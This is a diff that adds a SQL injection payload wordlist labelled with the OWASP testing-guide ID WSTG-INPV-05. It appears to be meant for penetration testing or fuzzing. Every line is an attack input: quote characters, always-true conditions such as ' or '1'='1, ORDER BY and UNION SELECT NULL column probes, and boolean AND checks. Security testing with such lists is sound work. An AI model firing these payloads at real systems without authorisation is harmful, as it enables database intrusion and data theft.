@@ -1,0 +1,37 @@
+# SQL Injection - Error-based payloads - WSTG-INPV-05
+'
+''
+`
+``
+,
+"
+""
+/
+//
+\
+\\
+;
+' or '1'='1
+' or '1'='1'--
+' or '1'='1'/*
+' or 1=1--
+' or 1=1#
+' or 1=1/*
+') or ('1'='1
+')) or (('1'='1
+' OR 1=1--
+" OR 1=1--
+' OR 'x'='x
+1' ORDER BY 1--
+1' ORDER BY 2--
+1' ORDER BY 3--
+1' GROUP BY 1,2--
+1' GROUP BY 1,2,3--
+' HAVING 1=1--
+' HAVING 1=0--
+' UNION SELECT NULL--
+' UNION SELECT NULL,NULL--
+' UNION SELECT NULL,NULL,NULL--
+1 AND 1=1
+1 AND 1=2
+1 AND (SELECT 1)=1
